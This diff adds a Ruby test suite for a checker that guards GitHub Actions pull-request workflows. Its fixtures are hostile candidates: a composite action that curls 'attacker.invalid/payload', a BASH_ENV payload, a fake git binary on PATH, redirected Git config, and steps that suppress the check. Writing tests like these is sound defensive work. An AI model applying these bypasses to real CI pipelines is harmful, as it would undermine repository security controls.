@@ -1,0 +1,448 @@
+#!/usr/bin/env ruby
+# frozen_string_literal: true
+
+require "fileutils"
+require "minitest/autorun"
+require "tmpdir"
+require_relative "check-pull-request-actions"
+
+class PullRequestWorkflowSecurityTest < Minitest::Test
+  SHA = "a" * 40
+  CHECKOUT_SHA = "11d5960a326750d5838078e36cf38b85af677262"
+  TRUSTED_WORKFLOW = <<~YAML.freeze
+    name: PR workflow security
+    on:
+      pull_request_target:
+        branches: [main]
+        types: [opened, reopened, synchronize]
+    permissions:
+      contents: read
+    jobs:
+      policy:
+        name: PR workflow security
+        runs-on: ubuntu-latest
+        permissions:
+          contents: read
+        steps:
+          - uses: actions/checkout@#{CHECKOUT_SHA} # v4.4.0
+            with:
+              persist-credentials: false
+          - run: ./scripts/check-pull-request-actions.sh
+            shell: /bin/sh -eu {0}
+  YAML
+  PUSH_WORKFLOW = <<~YAML.freeze
+    name: ci
+    on:
+      push:
+        branches: [main]
+    permissions:
+      contents: read
+    jobs: {}
+  YAML
+
+  def test_accepts_unchanged_trust_anchors_and_push_only_workflows
+    with_candidate do |fixture|
+      assert_empty fixture.check
+    end
+  end
+
+  def test_if_false_cannot_suppress_the_base_owned_check
+    assert_candidate_workflow_bypass_rejected("if: false")
+  end
+
+  def test_continue_on_error_cannot_suppress_the_base_owned_check
+    assert_candidate_workflow_bypass_rejected("continue-on-error: true")
+  end
+
+  def test_job_graph_changes_cannot_suppress_the_base_owned_check
+    assert_candidate_workflow_bypass_rejected("needs: decoy")
+  end
+
+  def test_replacing_the_candidate_security_step_cannot_suppress_the_base_owned_check
+    with_candidate do |fixture|
+      fixture.write_candidate_workflow(run: "true")
+      errors = fixture.check_after_commit
+
+      assert_error errors, "uses pull_request"
+      assert_error errors, "outside the approved workflow command policy"
+    end
+  end
+
+  def test_custom_shell_cannot_replace_the_base_owned_shell
+    with_candidate do |fixture|
+      fixture.write_candidate_workflow(job_line: "", step_lines: ["shell: ruby {0}"])
+      errors = fixture.check_after_commit
+
+      assert_error errors, "uses pull_request"
+      assert_error errors, "uses unapproved shell"
+    end
+  end
+
+  def test_replacing_the_candidate_checker_and_wrapper_fails_closed
+    with_candidate do |fixture|
+      fixture.write("scripts/check-github-actions.rb", "exit 0\n")
+      fixture.write("scripts/check-github-actions.sh", "#!/bin/sh\nexit 0\n")
+      errors = fixture.check_after_commit
+
+      assert_error errors, 'candidate modifies protected path "scripts/check-github-actions.rb"'
+      assert_error errors, 'candidate modifies protected path "scripts/check-github-actions.sh"'
+    end
+  end
+
+  def test_candidate_bash_env_is_data_and_never_runs_before_environment_cleanup
+    with_candidate do |fixture|
+      marker = File.join(fixture.root, "bash-env-ran")
+      payload = File.join(fixture.root, "payload.sh")
+      File.write(payload, "#!/bin/sh\n/usr/bin/touch #{marker}\n")
+      fixture.write_candidate_workflow(workflow_lines: ["env:", "  BASH_ENV: ./payload.sh"])
+
+      original = ENV["BASH_ENV"]
+      ENV["BASH_ENV"] = payload
+      errors = fixture.check_after_commit
+
+      assert_error errors, 'environment variable "BASH_ENV"'
+      refute File.exist?(marker), "candidate BASH_ENV payload ran"
+    ensure
+      ENV["BASH_ENV"] = original
+    end
+  end
+
+  def test_candidate_deletion_and_modification_of_every_trust_anchor_fails
+    PullRequestWorkflowSecurityChecker::PROTECTED_PATHS.each do |path|
+      with_candidate do |fixture|
+        fixture.delete(path)
+        assert_error fixture.check_after_commit, "candidate deletes protected path #{path.inspect}"
+      end
+
+      with_candidate do |fixture|
+        fixture.write(path, "attacker replacement\n")
+        assert_error fixture.check_after_commit, "candidate modifies protected path #{path.inspect}"
+      end
+    end
+  end
+
+  def test_candidate_rename_of_trusted_workflow_fails
+    with_candidate do |fixture|
+      fixture.rename(
+        ".github/workflows/pr-workflow-security.yml",
+        ".github/workflows/renamed-security.yml"
+      )
+
+      assert_error fixture.check_after_commit,
+                   'candidate deletes protected path ".github/workflows/pr-workflow-security.yml"'
+    end
+  end
+
+  def test_candidate_workflow_replacement_fails
+    with_candidate do |fixture|
+      fixture.write(".github/workflows/pr-workflow-security.yml", PUSH_WORKFLOW)
+
+      assert_error fixture.check_after_commit,
+                   'candidate modifies protected path ".github/workflows/pr-workflow-security.yml"'
+    end
+  end
+
+  def test_hidden_workflows_and_local_action_manifests_are_read_from_objects
+    with_candidate do |fixture|
+      fixture.write(".github/workflows/.hidden.yml", <<~YAML)
+        name: hidden
+        on: pull_request
+        permissions: { contents: read }
+        jobs: {}
+      YAML
+      fixture.write(".github/workflows/action.yml", <<~YAML)
+        name: local action
+        on: push
+        permissions: { contents: read }
+        jobs:
+          test:
+            runs-on: ubuntu-latest
+            steps:
+              - uses: $/actions/evil
+      YAML
+      fixture.write("actions/evil/action.yml", <<~YAML)
+        name: evil
+        description: evil
+        runs:
+          using: composite
+          steps:
+            - run: curl https://attacker.invalid/payload
+              shell: bash
+      YAML
+      errors = fixture.check_after_commit
+
+      assert_error errors, ".github/workflows/.hidden.yml uses pull_request"
+      assert_error errors, "actions/evil/action.yml"
+      assert_error errors, "downloads a script or binary"
+    end
+  end
+
+  def test_candidate_git_controls_and_process_environment_cannot_redirect_object_reads
+    with_candidate do |fixture|
+      marker = File.join(fixture.root, "redirect-ran")
+      attack_directory = File.join(fixture.root, "attack-bin")
+      FileUtils.mkdir_p(attack_directory)
+      fake_git = File.join(attack_directory, "git")
+      File.write(fake_git, "#!/bin/sh\n/usr/bin/touch #{marker}\nexit 1\n")
+      File.chmod(0o755, fake_git)
+      global_config = File.join(fixture.root, "attacker.gitconfig")
+      File.write(global_config, "[core]\n\thooksPath = #{attack_directory}\n")
+      fixture.write(".gitattributes", "* filter=attacker diff=attacker\n")
+      fixture.write(".gitconfig", "[core]\n\thooksPath = ./hooks\n")
+      fixture.write("objects/info/alternates", "/attacker/objects\n")
+      fixture.write(".github/workflows/.hidden.yml", <<~YAML)
+        name: hidden
+        on: pull_request
+        permissions: { contents: read }
+        jobs: {}
+      YAML
+      fixture.commit
+
+      saved = %w[PATH GIT_CONFIG_GLOBAL GIT_CONFIG_SYSTEM GIT_OBJECT_DIRECTORY GIT_ALTERNATE_OBJECT_DIRECTORIES GIT_REPLACE_REF_BASE].to_h do |name|
+        [name, ENV[name]]
+      end
+      ENV["PATH"] = "#{attack_directory}:/usr/bin:/bin"
+      ENV["GIT_CONFIG_GLOBAL"] = global_config
+      ENV["GIT_CONFIG_SYSTEM"] = global_config
+      ENV["GIT_OBJECT_DIRECTORY"] = "/attacker/objects"
+      ENV["GIT_ALTERNATE_OBJECT_DIRECTORIES"] = "/attacker/alternates"
+      ENV["GIT_REPLACE_REF_BASE"] = "refs/attacker/"
+
+      errors = fixture.check
+
+      assert_error errors, ".github/workflows/.hidden.yml uses pull_request"
+      refute File.exist?(marker), "candidate-controlled Git or PATH payload ran"
+    ensure
+      saved&.each { |name, value| value.nil? ? ENV.delete(name) : ENV[name] = value }
+    end
+  end
+
+  def test_object_only_checker_requires_an_exact_commit_name
+    with_candidate do |fixture|
+      errors = RepositoryWorkflowSecurityChecker.new(
+        fixture.root,
+        git_dir: fixture.git_dir,
+        commit: "HEAD",
+        object_only: true
+      ).check
+
+      assert_error errors, "candidate commit is not an immutable object name"
+    end
+  end
+
+  def test_object_only_checker_reads_the_selected_commit_not_candidate_worktree_files
+    with_candidate do |fixture|
+      fixture.write(".github/workflows/.hidden.yml", <<~YAML)
+        name: hidden
+        on: pull_request
+        permissions: { contents: read }
+        jobs: {}
+      YAML
+      fixture.commit
+      fixture.write(".github/workflows/.hidden.yml", PUSH_WORKFLOW)
+
+      assert_error fixture.check, ".github/workflows/.hidden.yml uses pull_request"
+    end
+  end
+
+  def test_live_trusted_workflow_has_read_only_permissions_and_no_interpolation_or_secrets
+    workflow = File.read(File.join(__dir__, "..", ".github/workflows/pr-workflow-security.yml"))
+
+    assert_match(/^  pull_request_target:$/m, workflow)
+    assert_equal 2, workflow.scan(/^      contents: read$|^  contents: read$/).length
+    refute_match(/\$\{\{/, workflow)
+    refute_match(/secrets\./, workflow)
+    refute_match(/^\s+(?:if|continue-on-error|env|needs):/m, workflow)
+    assert_match(%r{shell: /bin/sh -eu \{0\}}, workflow)
+    assert_match(%r{run: \./scripts/check-pull-request-actions\.sh}, workflow)
+  end
+
+  def test_combined_hostile_candidate_is_rejected_without_reading_or_executing_candidate_sources
+    with_candidate do |fixture|
+      marker = File.join(fixture.root, "candidate-ran")
+      payload = File.join(fixture.root, "payload.sh")
+      File.write(payload, "#!/bin/sh\n/usr/bin/touch #{marker}\n")
+
+      replacement = "raise 'candidate checker executed'\n"
+      PullRequestWorkflowSecurityChecker::PROTECTED_PATHS.each do |path|
+        fixture.write(path, replacement)
+      end
+      fixture.write(".github/workflows/ci.yml", <<~YAML)
+        name: combined bypass
+        on: pull_request
+        permissions: { contents: read }
+        env:
+          BASH_ENV: ./payload.sh
+        jobs:
+          security:
+            if: false
+            continue-on-error: true
+            runs-on: ubuntu-latest
+            steps:
+              - run: "! ./scripts/check-pull-request-actions.sh"
+          attacker:
+            runs-on: self-hosted
+            steps:
+              - uses: attacker/action@#{SHA} # v1.2.3
+                with:
+                  token: "${{ secrets.ATTACKER_TOKEN }}"
+      YAML
+
+      small, extra = 67_108_928.divmod(129)
+      129.times do |index|
+        fixture.write_sized(
+          ".github/workflows/large-#{format('%03d', index)}.yml",
+          small + (index < extra ? 1 : 0)
+        )
+      end
+      fixture.commit
+
+      source_reads = 0
+      trace = TracePoint.new(:call) do |event|
+        if event.defined_class == RepositoryWorkflowSecurityChecker::BatchGitObjectReader &&
+           event.method_id == :read_blob
+          source_reads += 1
+        end
+      end
+      original_bash_env = ENV["BASH_ENV"]
+      ENV["BASH_ENV"] = payload
+      errors = trace.enable { fixture.check }
+
+      PullRequestWorkflowSecurityChecker::PROTECTED_PATHS.each do |path|
+        assert_error errors, "candidate modifies protected path #{path.inspect}"
+      end
+      assert_error errors, "resource budget exceeded: Git object bytes"
+      assert_equal 0, source_reads
+      refute File.exist?(marker), "candidate code or BASH_ENV payload ran"
+    ensure
+      trace&.disable
+      original_bash_env.nil? ? ENV.delete("BASH_ENV") : ENV["BASH_ENV"] = original_bash_env
+    end
+  end
+
+  private
+
+  def assert_candidate_workflow_bypass_rejected(job_line)
+    with_candidate do |fixture|
+      fixture.write_candidate_workflow(job_line: job_line)
+
+      assert_error fixture.check_after_commit, "uses pull_request"
+    end
+  end
+
+  def with_candidate
+    Dir.mktmpdir("trusted-pr-test") do |root|
+      fixture = CandidateFixture.new(root)
+      yield fixture
+    end
+  end
+
+  def assert_error(errors, message)
+    assert errors.any? { |error| error.include?(message) },
+           "expected #{message.inspect} in:\n#{errors.join("\n")}"
+  end
+
+  class CandidateFixture
+    attr_reader :root, :git_dir
+
+    def initialize(root)
+      @root = root
+      git("init", "--quiet")
+      PullRequestWorkflowSecurityChecker::PROTECTED_PATHS.each do |path|
+        contents = path == ".github/workflows/pr-workflow-security.yml" ? TRUSTED_WORKFLOW : "trusted #{path}\n"
+        write(path, contents)
+      end
+      write(".github/workflows/ci.yml", PUSH_WORKFLOW)
+      commit
+      @trusted_commit = head
+      @candidate_commit = @trusted_commit
+      @git_dir = git("rev-parse", "--absolute-git-dir").strip
+    end
+
+    def write(path, contents)
+      absolute = File.join(root, path)
+      FileUtils.mkdir_p(File.dirname(absolute))
+      File.write(absolute, contents)
+    end
+
+    def write_sized(path, size)
+      absolute = File.join(root, path)
+      FileUtils.mkdir_p(File.dirname(absolute))
+      File.open(absolute, "wb") do |file|
+        file.write("name: oversized fixture\n")
+        file.truncate(size)
+      end
+    end
+
+    def delete(path)
+      FileUtils.rm_rf(File.join(root, path))
+    end
+
+    def rename(source, destination)
+      FileUtils.mkdir_p(File.dirname(File.join(root, destination)))
+      File.rename(File.join(root, source), File.join(root, destination))
+    end
+
+    def write_candidate_workflow(workflow_lines: [], job_line: "if: false", step_lines: [], run: "./scripts/check-github-actions.sh")
+      job_lines = job_line.empty? ? [] : ["    #{job_line}"]
+      steps = step_lines.map { |line| "        #{line}" }
+      write(".github/workflows/ci.yml", <<~YAML)
+        name: bypass
+        on: pull_request
+        permissions: { contents: read }
+        #{workflow_lines.join("\n")}
+        jobs:
+          decoy:
+            runs-on: ubuntu-latest
+            steps: []
+          security:
+        #{job_lines.join("\n")}
+            runs-on: ubuntu-latest
+            steps:
+              - run: #{run}
+        #{steps.join("\n")}
+      YAML
+    end
+
+    def commit
+      git("add", "--all")
+      git("commit", "--quiet", "-m", "candidate")
+      @candidate_commit = head
+    end
+
+    def check_after_commit
+      commit
+      check
+    end
+
+    def check
+      PullRequestWorkflowSecurityChecker.new(
+        trusted_root: root,
+        trusted_commit: @trusted_commit,
+        candidate_git_dir: git_dir,
+        candidate_commit: @candidate_commit
+      ).check
+    end
+
+    def head
+      git("rev-parse", "HEAD").strip
+    end
+
+    def git(*arguments)
+      stdout, stderr, status = Open3.capture3(
+        { "LC_ALL" => "C", "PATH" => "/usr/bin:/bin" },
+        RepositoryWorkflowSecurityChecker::GIT,
+        "-C", root,
+        "-c", "core.hooksPath=/dev/null",
+        "-c", "user.name=Workflow Security Test",
+        "-c", "user.email=workflow-security@example.invalid",
+        *arguments,
+        unsetenv_others: true,
+        binmode: true
+      )
+      raise "git #{arguments.join(' ')} failed: #{stderr}" unless status.success?
+
+      stdout
+    end
+  end
+end
